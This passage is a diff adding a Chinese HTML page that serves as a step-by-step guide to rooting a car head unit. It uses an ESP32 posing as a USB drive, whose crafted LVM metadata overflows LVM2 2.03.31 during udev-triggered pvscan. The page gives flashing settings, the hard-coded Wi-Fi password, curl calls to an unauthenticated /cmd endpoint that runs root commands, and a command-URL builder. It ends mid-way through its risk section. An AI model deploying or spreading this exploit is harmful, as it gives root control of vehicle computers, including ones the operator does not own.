@@ -1,0 +1,771 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>2026.26.300.12 root 实现 · 交互图解</title>
+<style>
+:root{
+  --bg:#f6f7f9; --card:#ffffff; --ink:#16181d; --muted:#5c6470; --line:#e3e6ec;
+  --blue:#2456d6; --blue-soft:#eaf0ff; --hot:#c2410c; --hot-soft:#fff1e8;
+  --warm:#a16207; --warm-soft:#fff7e0; --mid:#0f766e; --mid-soft:#e6f6f4;
+  --zero:#8a93a3; --zero-soft:#eef0f4; --ok:#15803d; --ok-soft:#e7f6ec;
+  --bad:#b91c1c; --bad-soft:#fdecec; --code-bg:#0f1420; --code-ink:#dbe4f0;
+  --radius:14px; --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;
+  --sans:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",sans-serif;
+}
+@media (prefers-color-scheme: dark){
+  :root{
+    --bg:#0d1015; --card:#141922; --ink:#e7ebf2; --muted:#98a2b3; --line:#242c39;
+    --blue:#7ea6ff; --blue-soft:#16233f; --hot:#ff9a6b; --hot-soft:#2e1a11;
+    --warm:#f0c060; --warm-soft:#2b2210; --mid:#5fd3c6; --mid-soft:#0f2a27;
+    --zero:#7c8797; --zero-soft:#1b212c; --ok:#6fd08c; --ok-soft:#12291b;
+    --bad:#ff8a8a; --bad-soft:#301416; --code-bg:#080b11; --code-ink:#cfd9e8;
+  }
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--sans);font-size:15px;line-height:1.65;-webkit-font-smoothing:antialiased}
+.wrap{max-width:1080px;margin:0 auto;padding:0 20px}
+a{color:var(--blue)}
+code,kbd{font-family:var(--mono);font-size:.88em;background:var(--zero-soft);padding:.1em .38em;border-radius:5px;color:var(--ink)}
+pre{margin:0;background:var(--code-bg);color:var(--code-ink);padding:14px 16px;border-radius:10px;overflow:auto;font-family:var(--mono);font-size:12.5px;line-height:1.55;white-space:pre}
+pre b{color:#8fd0ff;font-weight:500}
+
+/* header */
+header.top{background:var(--card);border-bottom:1px solid var(--line);position:sticky;top:0;z-index:20}
+.top .wrap{display:flex;flex-direction:column;gap:12px;padding-top:16px}
+.brand{display:flex;flex-wrap:wrap;align-items:baseline;gap:10px 14px}
+.brand h1{font-size:22px;margin:0;letter-spacing:.2px}
+.chip{font-size:12px;padding:2px 10px;border-radius:999px;background:var(--blue-soft);color:var(--blue);border:1px solid transparent;white-space:nowrap}
+.chip.hot{background:var(--hot-soft);color:var(--hot)}
+.brand .sub{margin:0;color:var(--muted);font-size:13px;flex-basis:100%}
+nav.tabs{display:flex;gap:4px;overflow-x:auto;padding-bottom:0}
+nav.tabs button{appearance:none;border:0;background:transparent;color:var(--muted);font:inherit;font-size:14px;padding:9px 14px;border-radius:10px 10px 0 0;cursor:pointer;white-space:nowrap;border-bottom:2px solid transparent}
+nav.tabs button:hover{color:var(--ink);background:var(--zero-soft)}
+nav.tabs button[aria-selected="true"]{color:var(--blue);border-bottom-color:var(--blue);font-weight:600}
+
+main{padding:26px 0 70px}
+section.tab{display:none}
+section.tab.active{display:block;animation:fade .18s ease}
+@keyframes fade{from{opacity:.4;transform:translateY(3px)}to{opacity:1;transform:none}}
+
+h2{font-size:19px;margin:30px 0 12px}
+h2:first-child{margin-top:0}
+h3{font-size:16px;margin:0 0 8px}
+.lead{color:var(--muted);margin:0 0 16px;font-size:14px}
+
+.card{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);padding:18px 20px}
+.grid{display:grid;gap:14px}
+.g3{grid-template-columns:repeat(3,minmax(0,1fr))}
+.g2{grid-template-columns:repeat(2,minmax(0,1fr))}
+@media(max-width:820px){.g3,.g2{grid-template-columns:1fr}}
+.k{font-size:12px;color:var(--muted);text-transform:uppercase;letter-spacing:.6px;margin-bottom:6px}
+.big{font-size:17px;font-weight:600;line-height:1.45}
+.card p{margin:6px 0 0;color:var(--muted);font-size:13.5px}
+.card p.ink{color:var(--ink)}
+
+/* banner */
+.notice{display:flex;gap:12px;align-items:flex-start;border:1px solid color-mix(in srgb,var(--hot) 35%,transparent);background:var(--hot-soft);border-radius:var(--radius);padding:14px 18px;margin-bottom:18px}
+.notice .ic{flex:0 0 auto;width:20px;height:20px;border-radius:50%;background:var(--hot);color:#fff;display:grid;place-items:center;font-size:12px;font-weight:700;margin-top:2px}
+.notice strong{color:var(--hot)}
+.notice p{margin:2px 0 0;color:var(--ink);font-size:13.5px}
+
+/* stepper */
+.stepper{display:grid;grid-template-columns:290px 1fr;gap:16px;align-items:start}
+@media(max-width:820px){.stepper{grid-template-columns:1fr}}
+.steps{display:flex;flex-direction:column;gap:6px}
+.steps button{display:flex;gap:10px;align-items:center;text-align:left;width:100%;border:1px solid var(--line);background:var(--card);border-radius:11px;padding:10px 12px;font:inherit;font-size:14px;color:var(--ink);cursor:pointer}
+.steps button .n{flex:0 0 auto;width:24px;height:24px;border-radius:50%;background:var(--zero-soft);color:var(--muted);display:grid;place-items:center;font-size:12px;font-weight:700}
+.steps button[aria-current="true"]{border-color:var(--blue);background:var(--blue-soft)}
+.steps button[aria-current="true"] .n{background:var(--blue);color:#fff}
+.steps button small{display:block;color:var(--muted);font-size:12px;font-weight:400}
+.detail{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);padding:20px 22px;min-height:320px}
+.detail h3{font-size:17px;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.detail .tag{font-size:11.5px;padding:2px 8px;border-radius:999px;background:var(--blue-soft);color:var(--blue);font-weight:500}
+.detail p{color:var(--ink);font-size:14.5px;margin:10px 0}
+.detail ul{margin:8px 0;padding-left:20px;color:var(--ink);font-size:14px}
+.detail li{margin:4px 0}
+.detail .kv{display:grid;grid-template-columns:110px 1fr;gap:4px 12px;font-size:13.5px;margin:10px 0;padding:10px 12px;background:var(--zero-soft);border-radius:10px}
+.detail .kv b{color:var(--muted);font-weight:500}
+.detail pre{margin-top:10px}
+.detail .tip{margin-top:12px;font-size:13px;color:var(--muted);border-left:3px solid var(--blue);padding:4px 10px;background:var(--blue-soft);border-radius:0 8px 8px 0}
+.arrows{display:flex;gap:8px;margin-top:14px;justify-content:flex-end}
+.arrows button{border:1px solid var(--line);background:var(--card);color:var(--ink);font:inherit;font-size:13px;padding:7px 14px;border-radius:9px;cursor:pointer}
+.arrows button:hover{border-color:var(--blue);color:var(--blue)}
+
+/* tables */
+table{width:100%;border-collapse:collapse;font-size:13.5px}
+.tbl{background:var(--card);border:1px solid var(--line);border-radius:var(--radius);overflow:hidden}
+.tbl.scroll{overflow-x:auto}
+th,td{text-align:left;padding:9px 12px;border-bottom:1px solid var(--line);vertical-align:top}
+tr:last-child td{border-bottom:0}
+th{color:var(--muted);font-weight:500;font-size:12.5px;background:var(--zero-soft)}
+td.mono,th.mono{font-family:var(--mono);font-size:12.5px}
+tr.hl td{background:var(--blue-soft)}
+.pill{display:inline-block;font-size:11.5px;padding:1px 8px;border-radius:999px;white-space:nowrap}
+.pill.b{background:var(--blue-soft);color:var(--blue)}
+.pill.h{background:var(--hot-soft);color:var(--hot)}
+.pill.w{background:var(--warm-soft);color:var(--warm)}
+.pill.m{background:var(--mid-soft);color:var(--mid)}
+.pill.z{background:var(--zero-soft);color:var(--muted)}
+.pill.ok{background:var(--ok-soft);color:var(--ok)}
+.pill.bad{background:var(--bad-soft);color:var(--bad)}
+
+/* disk map */
+.track{display:flex;gap:4px;margin-top:8px}
+.seg{flex-basis:0;min-width:0;border-radius:9px;border:1px solid transparent;padding:8px 6px;cursor:pointer;font-size:12px;line-height:1.3;text-align:center;overflow:hidden;white-space:nowrap;text-overflow:ellipsis;transition:transform .1s ease}
+.seg:hover{transform:translateY(-1px)}
+.seg b{display:block;font-family:var(--mono);font-size:12px;font-weight:600}
+.seg span{color:var(--muted);font-size:11px}
+.seg[aria-current="true"]{outline:2px solid var(--ink);outline-offset:1px}
+.seg.hot{background:var(--hot-soft);border-color:color-mix(in srgb,var(--hot) 35%,transparent)} .seg.hot b{color:var(--hot)}
+.seg.warm{background:var(--warm-soft);border-color:color-mix(in srgb,var(--warm) 35%,transparent)} .seg.warm b{color:var(--warm)}
+.seg.mid{background:var(--mid-soft);border-color:color-mix(in srgb,var(--mid) 35%,transparent)} .seg.mid b{color:var(--mid)}
+.seg.zero{background:var(--zero-soft);border-color:var(--line)} .seg.zero b{color:var(--zero)}
+.axis{display:flex;justify-content:space-between;color:var(--muted);font-size:11.5px;font-family:var(--mono);margin-top:4px}
+#diskDetail{margin-top:14px}
+#diskDetail .title{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin-bottom:6px}
+#diskDetail h3{margin:0}
+
+/* ops */
+.gate{display:flex;gap:12px;align-items:flex-start;background:var(--card);border:1px dashed color-mix(in srgb,var(--hot) 45%,transparent);border-radius:var(--radius);padding:14px 18px;margin-bottom:16px}
+.gate input{margin-top:4px;width:17px;height:17px;accent-color:var(--hot)}
+.gate label{font-size:13.5px;cursor:pointer;color:var(--ink)}
+.gate label small{display:block;color:var(--muted);font-size:12.5px}
+.locked{position:relative}
+.locked > .lockmask{display:none}
+.locked.lock > .lockmask{display:grid;place-items:center;position:absolute;inset:0;background:color-mix(in srgb,var(--bg) 78%,transparent);backdrop-filter:blur(3px);border-radius:var(--radius);z-index:5;text-align:center;padding:20px;font-size:14px;color:var(--muted)}
+.locked.lock > .lockbody{opacity:.35;pointer-events:none;user-select:none;filter:grayscale(.5)}
+.step{display:grid;grid-template-columns:34px 1fr;gap:14px;padding:16px 0;border-bottom:1px solid var(--line)}
+.step:last-child{border-bottom:0}
+.step .idx{width:30px;height:30px;border-radius:9px;background:var(--blue);color:#fff;display:grid;place-items:center;font-weight:700;font-size:14px}
+.step h3{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.step .body > :first-child{margin-top:0}
+.step p{font-size:14px;color:var(--ink);margin:6px 0}
+.step .hint{font-size:13px;color:var(--muted);margin-top:8px}
+.codeblk{position:relative;margin-top:10px}
+.codeblk pre{padding-right:74px}
+.copy{position:absolute;top:8px;right:8px;border:1px solid #2a3546;background:#182130;color:#c6d3e6;font:inherit;font-size:12px;padding:3px 9px;border-radius:7px;cursor:pointer}
+.copy:hover{background:#223047}
+.copy.done{color:#7ee2a0;border-color:#2f5a3d}
+
+.checks{list-style:none;margin:8px 0 0;padding:0;display:grid;gap:6px}
+.checks li{display:flex;gap:9px;align-items:flex-start;font-size:14px}
+.checks input{margin-top:5px;accent-color:var(--ok);width:15px;height:15px}
+.checks li.done label{color:var(--muted);text-decoration:line-through}
+
+details{border:1px solid var(--line);border-radius:11px;background:var(--card);padding:10px 14px;margin-top:8px}
+details summary{cursor:pointer;font-size:14px;font-weight:500}
+details p{font-size:13.5px;color:var(--muted);margin:8px 0 2px}
+
+/* diag */
+textarea{width:100%;min-height:120px;resize:vertical;background:var(--card);color:var(--ink);border:1px solid var(--line);border-radius:11px;padding:12px 14px;font-family:var(--mono);font-size:12.5px;line-height:1.5}
+textarea:focus,input[type=text]:focus{outline:2px solid color-mix(in srgb,var(--blue) 50%,transparent);outline-offset:1px}
+.btn{appearance:none;border:1px solid var(--line);background:var(--card);color:var(--ink);font:inherit;font-size:13.5px;padding:8px 14px;border-radius:10px;cursor:pointer}
+.btn:hover{border-color:var(--blue);color:var(--blue)}
+.btn.primary{background:var(--blue);border-color:var(--blue);color:#fff}
+.btn.primary:hover{opacity:.92;color:#fff}
+.row{display:flex;gap:8px;flex-wrap:wrap;align-items:center;margin-top:10px}
+#diagOut{margin-top:14px;display:grid;gap:8px}
+.vd{display:flex;gap:10px;align-items:flex-start;border-radius:11px;padding:10px 14px;font-size:13.5px;border:1px solid var(--line);background:var(--card)}
+.vd.ok{border-color:color-mix(in srgb,var(--ok) 40%,transparent);background:var(--ok-soft)}
+.vd.bad{border-color:color-mix(in srgb,var(--bad) 40%,transparent);background:var(--bad-soft)}
+.vd.warn{border-color:color-mix(in srgb,var(--warm) 45%,transparent);background:var(--warm-soft)}
+.vd .s{font-weight:600;white-space:nowrap}
+.vd.ok .s{color:var(--ok)} .vd.bad .s{color:var(--bad)} .vd.warn .s{color:var(--warm)}
+
+/* cmd builder */
+.cmdrow{display:flex;gap:8px;flex-wrap:wrap;margin-top:8px}
+input[type=text]{flex:1;min-width:220px;background:var(--card);color:var(--ink);border:1px solid var(--line);border-radius:10px;padding:9px 12px;font-family:var(--mono);font-size:13px}
+.outurl{margin-top:10px;background:var(--code-bg);color:var(--code-ink);border-radius:10px;padding:11px 14px;font-family:var(--mono);font-size:12.5px;word-break:break-all;min-height:22px}
+.outurl .dim{color:#7b8aa3}
+
+/* risk */
+.risk h3{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.risk p{margin:6px 0 0}
+footer{border-top:1px solid var(--line);color:var(--muted);font-size:12.5px;padding:18px 0 40px;background:var(--card)}
+footer .wrap{display:flex;flex-wrap:wrap;gap:6px 18px;justify-content:space-between}
+.hidden{display:none!important}
+</style>
+</head>
+<body>
+
+<header class="top">
+  <div class="wrap">
+    <div class="brand">
+      <h1>2026.26.300.12 root 实现</h1>
+      <span class="chip">交互图解</span>
+      <span class="chip hot">仅限自有车辆 / 安全研究</span>
+      <p class="sub">esp32-lvm-gadget 文件包静态分析 · 小白版说明与操作台（本页只是说明书，不会执行任何操作）</p>
+    </div>
+    <nav class="tabs" role="tablist" aria-label="页面导航">
+      <button role="tab" id="tab-how" aria-controls="p-how" aria-selected="true" data-tab="how">① 看懂原理</button>
+      <button role="tab" id="tab-files" aria-controls="p-files" aria-selected="false" data-tab="files">② 看懂文件</button>
+      <button role="tab" id="tab-ops" aria-controls="p-ops" aria-selected="false" data-tab="ops">③ 动手操作</button>
+      <button role="tab" id="tab-diag" aria-controls="p-diag" aria-selected="false" data-tab="diag">④ 看懂遥测</button>
+      <button role="tab" id="tab-risk" aria-controls="p-risk" aria-selected="false" data-tab="risk">⑤ 风险与限制</button>
+    </nav>
+  </div>
+</header>
+
+<main class="wrap">
+
+  <!-- ============ 1. 原理 ============ -->
+  <section class="tab active" id="p-how" role="tabpanel" aria-labelledby="tab-how">
+    <div class="notice">
+      <div class="ic">!</div>
+      <div>
+        <strong>先读这一段</strong>
+        <p>这是一份<b>静态分析</b>的图解：告诉你文件包里到底是什么、值不值得用、坑在哪。它<b>不是</b>操作授权——真正动手前，请确认车辆为你本人合法所有、停在非公共道路、你已了解可能影响保修与安全。</p>
+      </div>
+    </div>
+
+    <div class="grid g3">
+      <div class="card">
+        <div class="k">一句话</div>
+        <div class="big">一个"假 U 盘"，骗车机自己把 root 交出来</div>
+        <p>ESP32 板子伪装成 128MiB 的 U 盘；车机插上后会自动以 root 身份跑 <code>lvm pvscan</code> 去读盘上的 LVM 信息——而那份 LVM 信息是特制的，会让它<b>越界写内存并执行扇区 0 的脚本</b>。</p>
+      </div>
+      <div class="card">
+        <div class="k">用到了什么</div>
+        <div class="big">两个"老好人"</div>
+        <p>① udev 的 <code>69-dm-lvm.rules</code>：新块设备一出现就调 root 的 <code>lvm pvscan</code>；<br>② LVM2 2.03.31 解析 VG 元数据时<b>没校验</b> <code>stripe_count</code> 和真实列表是否一致。</p>
+      </div>
+      <div class="card">
+        <div class="k">拿到之后能干嘛</div>
+        <div class="big">一个只能在本 U 盘在场的 root 会话</div>
+        <p>方案 A（marker 版）：写一段证据到盘上，证明"我是 root"。<br>方案 B（agent 版，<b>当前固件用的</b>）：驻留一个 root shell，通过 Wi-Fi 热点里的网页/接口收发命令。<b>不持久化</b>：拔盘或重启车机就没了。</p>
+      </div>
+    </div>
+
+    <h2>六步看懂整条链</h2>
+    <p class="lead">点左边任意一步看细节，或用底部"上一步 / 下一步"顺序阅读。</p>
+    <div class="stepper">
+      <div class="steps" id="steps"></div>
+      <div class="detail" id="stepDetail"></div>
+    </div>
+  </section>
+
+  <!-- ============ 2. 文件 ============ -->
+  <section class="tab" id="p-files" role="tabpanel" aria-labelledby="tab-files">
+    <h2>包里有什么：12 个文件</h2>
+    <p class="lead">压缩包解压后共 12 个真实文件（另有一堆 macOS 的 <code>__MACOSX/._*</code> 垃圾，忽略）。</p>
+    <div class="tbl scroll">
+      <table>
+        <thead><tr><th>文件</th><th>大小</th><th class="mono">sha256 前缀</th><th>一句话说明</th></tr></thead>
+        <tbody id="fileRows"></tbody>
+      </table>
+    </div>
+
+    <h2>虚拟 U 盘长什么样</h2>
+    <p class="lead">固件对外只读地"合成"出一个 128 MiB 磁盘（262144 个 512 字节扇区）。真正有内容的只有 21 个扇区和后面几段 RAM 区域——<b>点任意一块看它是什么</b>。</p>
+
+    <div class="card">
+      <div class="k">低地址：真实存在的 21 个扇区（LBA 0 · 21）</div>
+      <div class="track" id="trackA"></div>
+      <div class="axis"><span>LBA 0</span><span>…</span><span>LBA 131071</span></div>
+      <div class="k" style="margin-top:18px">高地址：只有 RAM 里存在的"控制区"（LBA 131072 起）</div>
+      <div class="track" id="trackB"></div>
+      <div class="axis"><span>131072</span><span>131200</span><span>131328</span><span>131448</span></div>
+    </div>
+    <div id="diskDetail" class="card"></div>
+
+    <h2>四个 blob 有什么不一样</h2>
+    <p class="lead">包里其实有 4 份"21 扇区 blob"，所有文件关系如下（<span class="pill b">当前 .ino 使用</span> 是真正会被编译进固件的那一份）：</p>
+    <div class="tbl scroll">
+      <table>
+        <thead><tr><th>blob</th><th>sha256 前缀</th><th>扇区 0</th><th class="mono">pe49 / pe55 / pe59 / pe61</th><th>和基准的关系</th></tr></thead>
+        <tbody id="blobRows"></tbody>
+      </table>
+    </div>
+    <p class="lead" style="margin-top:10px">规律：<b>pe49 = filter 偏移 F − 0x230</b>（候选表里 22 个 F 全按这个公式生成）；A/B 两种系统布局之间，pe55/59/61 分别差 +8/+16/+16。说明这 4 个数不是随便写的"盘上 extent 号"，而是覆盖指针用的<b>调好参数</b>。</p>
+
+    <h2>候选表 44 个是什么</h2>
+    <div class="card">
+      <p class="ink" style="margin-top:0">`usb_candidates.h` 里塞了 <b>44 个 blob</b> = 2 种系统布局（A / B）× 22 个 filter 偏移。旧固件会逐个循环试，命中为止。但<b>当前 `.ino` 已经不用它了</b>，只写死 <code>B_66030</code> 一个；所以它是"死代码"，留着只作参考。</p>
+    </div>
+  </section>
+
+  <!-- ============ 3. 操作 ============ -->
+  <section class="tab" id="p-ops" role="tabpanel" aria-labelledby="tab-ops">
+    <div class="gate">
+      <input type="checkbox" id="gate">
+      <label for="gate">动手前请确认：这辆车是<b>我本人合法所有</b>；操作时停在<b>非公共道路</b>、发动机/行驶系统不参与；我了解可能影响保修与安全，并已阅读「风险与限制」。</label>
+    </div>
+
+    <div class="locked lock" id="opsLock">
+      <div class="lockmask">勾选上方确认框后，操作步骤会显示出来</div>
+      <div class="lockbody">
+
+        <h2>第 0 步 · 准备清单</h2>
+        <div class="card">
+          <ul class="checks" id="checklist">
+            <li><input type="checkbox" id="c1"><label for="c1">ESP32-S3 开发板：16MB Flash + 8MB OPI PSRAM（如 Waveshare ESP32-S3-RS485-CAN）</label></li>
+            <li><input type="checkbox" id="c2"><label for="c2">能传数据的 USB-C 线 + 一台装了 Arduino IDE 的电脑</label></li>
+            <li><input type="checkbox" id="c3"><label for="c3">Arduino IDE 已装 <code>esp32 by Espressif Systems</code> 3.x 核心</label></li>
+            <li><input type="checkbox" id="c4"><label for="c4">下载本仓库 <code>esp32-lvm-gadget/</code> 整个文件夹（不是只下 .ino）</label></li>
+            <li><input type="checkbox" id="c5"><label for="c5">车机 USB-C 口能当“主机”用（能读 U 盘），且插上时车机处于工作状态</label></li>
+          </ul>
+        </div>
+
+        <h2>第 1 步 · 打开工程</h2>
+        <div class="card">
+          <p class="ink" style="margin-top:0">把整个 <code>esp32-lvm-gadget/</code> 文件夹放到电脑上，用 Arduino IDE 打开里面的 <code>esp32-lvm-gadget.ino</code>。</p>
+          <div class="kv" style="grid-template-columns:1fr;background:var(--warn-soft);border-radius:10px;padding:10px 12px;font-size:13.5px">
+            <span style="color:var(--warm)">⚠ 注意：原 README 说要准备 <code>usb_blob.h</code>，但<b>当前代码实际 include 的是 <code>usb_blob_cmd.h</code></b>（agent 版）。同目录里有它就行，不用动。</span>
+          </div>
+        </div>
+
+        <h2>第 2 步 · Arduino IDE 设置（点开每一项照着选）</h2>
+        <div class="tbl">
+          <table>
+            <thead><tr><th>菜单项</th><th>选什么</th><th>为什么</th></tr></thead>
+            <tbody>
+              <tr><td>Board</td><td class="mono">ESP32S3 Dev Module</td><td>芯片是 ESP32-S3</td></tr>
+              <tr><td>Flash Size</td><td class="mono">16MB (128Mb)</td><td>板载 16MB Flash</td></tr>
+              <tr><td>PSRAM</td><td class="mono">OPI PSRAM</td><td>板载 8MB PSRAM</td></tr>
+              <tr><td>Partition Scheme</td><td class="mono">16M Flash (3MB APP/9.9MB FATFS)</td><td>任意 16M 方案都行</td></tr>
+              <tr class="hl"><td>USB Mode</td><td class="mono">USB-OTG (TinyUSB)</td><td><b>必须</b>，否则编译直接报错（代码里有 <code>#error</code> 拦截）</td></tr>
+              <tr class="hl"><td>USB CDC On Boot</td><td class="mono">Disabled</td><td rowspan="3">这三个都关掉，避免和代码自建的 U 盘功能冲突</td></tr>
+              <tr class="hl"><td>USB MSC On Boot</td><td class="mono">Disabled</td></tr>
+              <tr class="hl"><td>USB DFU On Boot</td><td class="mono">Disabled</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <h2>第 3 步 · 编译并烧录</h2>
+        <div class="card">
+          <p class="ink" style="margin-top:0">板子 Type-C 接电脑 → 点「上传」。<b>进不去下载模式</b>时：按住 <kbd>BOOT</kbd> → 点一下 <kbd>RESET</kbd> → 松开 <kbd>BOOT</kbd> → 再点 Upload。</p>
+          <p>提示：烧录完成后板子进入 USB 设备模式，下次再烧录同样要 BOOT+RESET。</p>
+        </div>
+
+        <h2>第 4 步 · 插到车机，连上它</h2>
+        <div class="card">
+          <div class="step" style="border:0;padding:0;grid-template-columns:26px 1fr">
+            <div class="idx" style="width:24px;height:24px;border-radius:7px;font-size:12px">A</div>
+            <div class="body"><p style="margin:0">拔掉电脑上的线，把板子插到<b>车机 USB-C 口</b>（板子由车机 5V 供电；若掉电可改用 7–36V 端子供电）。</p></div>
+          </div>
+          <div class="step" style="border:0;padding:10px 0 0;grid-template-columns:26px 1fr">
+            <div class="idx" style="width:24px;height:24px;border-radius:7px;font-size:12px">B</div>
+            <div class="body"><p style="margin:0">手机/电脑连 Wi-Fi：<b>SSID <code>lvm-gadget</code></b>，<b>密码 <code>lvmtest123</code></b>（没有外网是正常的）。</p></div>
+          </div>
+          <div class="step" style="border:0;padding:10px 0 0;grid-template-columns:26px 1fr">
+            <div class="idx" style="width:24px;height:24px;border-radius:7px;font-size:12px">C</div>
+            <div class="body"><p style="margin:0">浏览器打开 <code>http://192.168.4.1/ui</code> —— 这就是最傻瓜的网页版命令行；或者用下面这些接口。</p></div>
+          </div>
+        </div>
+
+        <h2>第 5 步 · 常用接口（点右上角复制）</h2>
+        <div class="grid g2">
+          <div class="card">
+            <h3>看总览（遥测）</h3>
+            <div class="codeblk"><pre>curl -s http://192.168.4.1/</pre><button class="copy">复制</button></div>
+            <p>返回 JSON：车机读了多少扇区、有没有读到元数据、命令发没发出去。</p>
+          </div>
+          <div class="card">
+            <h3>看逐条事件</h3>
+            <div class="codeblk"><pre>curl -s http://192.168.4.1/events</pre><button class="copy">复制</button></div>
+            <p>最近 160 条 R/W/S 记录（约 80 秒就会被刷满一圈）。</p>
+          </div>
+          <div class="card">
+            <h3>发一条命令</h3>
+            <div class="codeblk"><pre>curl -s "http://192.168.4.1/cmd?x=id%3B%20uname%20-a"</pre><button class="copy">复制</button></div>
+            <p>命令里特殊字符要做 URL 编码——用本页下方的「命令构造器」省事。上限 480 字节。</p>
+          </div>
+          <div class="card">
+            <h3>取命令结果</h3>
+            <div class="codeblk"><pre>curl -s http://192.168.4.1/out</pre><button class="copy">复制</button></div>
+            <p>第一行 <code>STATUS=done</code> 表示跑完了；<code>pending</code> 表示 agent 还没执行完（等 1~2 秒再取）。最多 16 KiB。</p>
+          </div>
+        </div>
+
+        <h2>命令构造器</h2>
+        <div class="card">
+          <p style="margin-top:0">在下面输入想在车机上跑的命令（如 <code>id</code>、<code>uname -a</code>、<code>ls -la /</code>），自动生成可直接粘贴的 URL：</p>
+          <div class="cmdrow">
+            <input type="text" id="cmdIn" placeholder="id; uname -a" value="id; uname -a" spellcheck="false">
+            <button class="btn" id="cmdBuild">生成</button>
+            <button class="btn" id="cmdCopy">复制 URL</button>
+          </div>
+          <div class="outurl" id="cmdOut"></div>
+          <p class="hint" id="cmdHint" style="font-size:12.5px;color:var(--muted);margin-top:6px"></p>
+        </div>
+
+        <h2>常见坑</h2>
+        <details><summary>编译报错 “USB Mode must be 'USB-OTG (TinyUSB)'”</summary><p>Tools 菜单里的 USB Mode 还是默认的 Hardware CDC/JTAG，改回 USB-OTG (TinyUSB) 再编译。</p></details>
+        <details><summary>插上后车机没反应 / 不到 /tmp</summary><p>先看 <code>GET /</code> 里的 <code>reads</code> 是不是 0：是 0 说明车机根本没枚举/没扫描这个 U 盘（换 USB 口、确认口支持数据、把车机唤醒）。再去「④ 看懂遥测」粘贴 JSON 看卡在哪一步。</p></details>
+        <details><summary>发完命令一直 pending</summary><p>① 命令超过 480 字节被截断；② 命令卡住了（如 <code>sleep</code> 很久、要交互输入）——agent 没有超时强杀，会一直堵着；③ 车机侧 pvscan 那段没成功（agent 根本没驻留）。</p></details>
+        <details><summary>过一会儿 Wi-Fi 断了 / 板子重启</summary><p>供电不足：板子从车机 USB-C 取 5V，Wi-Fi 发射峰值大时会掉压。改用 7–36V 端子供电（注意共地）或降低发射功率。</p></details>
+        <details><summary>拔了重插后要重新来吗？</summary><p>要。root 不持久化：所有状态都在 RAM，拔盘/重启即清空；重插会重新走一遍 udev→pvscan。注意重插可能触发第二个 agent 实例，同一条命令被执行两次。</p></details>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 4. 遥测 ============ -->
+  <section class="tab" id="p-diag" role="tabpanel" aria-labelledby="tab-diag">
+    <h2>粘贴遥测 JSON，帮你判读卡在哪</h2>
+    <p class="lead">从 <code>http://192.168.4.1/</code> 复制那段 JSON 贴进来，点「判读」。也可以先贴示例试试。</p>
+    <textarea id="diagIn" spellcheck="false" placeholder='{"img":"B_66030","reads":90,"writes":1,"read_sector0":true,...}'></textarea>
+    <div class="row">
+      <button class="btn primary" id="diagRun">判读</button>
+      <button class="btn" id="diagSample">填入示例</button>
+      <button class="btn" id="diagFail">填入失败示例</button>
+      <span id="diagErr" style="color:var(--bad);font-size:13px"></span>
+    </div>
+    <div id="diagOut"></div>
+
+    <h2>字段都是什么意思</h2>
+    <div class="tbl scroll">
+      <table>
+        <thead><tr><th class="mono">字段</th><th>含义</th><th>小白翻译</th></tr></thead>
+        <tbody>
+          <tr><td class="mono">reads</td><td>主机读了多少次扇区</td><td>车机有没有在"翻"你的 U 盘</td></tr>
+          <tr><td class="mono">writes</td><td>主机写了多少次</td><td>有没有东西往你 U 盘上写（agent 的标志/输出）</td></tr>
+          <tr><td class="mono">read_sector0</td><td>读过 LBA 0</td><td>读到扇区 0 = 系统在按"块设备"看这块盘</td></tr>
+          <tr><td class="mono">read_label</td><td>读过 LBA 1</td><td>认出 <code>LABELONE</code> = 认出这是一块 LVM 物理卷</td></tr>
+          <tr><td class="mono">read_mda</td><td>读过 LBA 8..20</td><td>读了元数据区 = <code>lvm pvscan</code> 真的在解析了</td></tr>
+          <tr><td class="mono">read_other</td><td>读过 LBA ≥ 21</td><td>读到了高地址（比如 131072 的 agent 脚本）</td></tr>
+          <tr><td class="mono">startstop</td><td>收到过 SCSI 启停命令</td><td>主机尝试弹出/停转（少见）</td></tr>
+          <tr><td class="mono">first_read_lba</td><td>第一次读的 LBA</td><td>通常 0</td></tr>
+          <tr><td class="mono">cmd_id</td><td>当前命令 id</td><td>0 = 还没从网页发过命令</td></tr>
+          <tr><td class="mono">out_len</td><td>已捕获的输出字节数</td><td>&gt;0 = agent 已经写回输出</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <p class="lead" style="margin-top:10px">老 README 里提到的 <code>marker</code> 字段和 <code>/marker</code> 接口<b>在新固件里已经没有了</b>（那是旧版 marker 固件的遥测），别再照旧文档找它。</p>
+  </section>
+
+  <!-- ============ 5. 风险 ============ -->
+  <section class="tab" id="p-risk" role="tabpanel" aria-labelledby="tab-risk">
+    <h2>风险与限制，说在前面</h2>
+    <div class="grid g2 risk">
+      <div class="card">
+        <h3><span class="pill bad">高</span>无鉴权的 root 通道</h3>
+        <p>Wi-Fi 口令写死在固件和 README 里（<code>lvmtest123</code>），HTTP 是明文、没有 token，<code>/cmd</code> 用 GET 就能触发。<b>热点覆盖范围内任何知道口令的人</b>都能在车机上以 root 执行命令。用完不拔盘 = 把 root shell 留在车上。</p>
+      </div>
+      <div class="card">
+        <h3><span class="pill bad">高</span>盲打堆越界写</h3>
+        <p>利用依赖"目标 lvm2 二进制布局 + udev 环境变量个数 + 堆状态"三重命中。命不中时 <code>pvscan</code> 大概率崩溃（SIGSEGV）——运行在 udev 热插拔链路上，可能表现为 udev 重试/超时、<code>dmesg</code> 刷错误。无人能保证它不误伤相邻内存对象。</p>
+      </div>
+      <div class="card">
+        <h3><span class="pill w">中</span>版本绑定，升级即失效</h3>
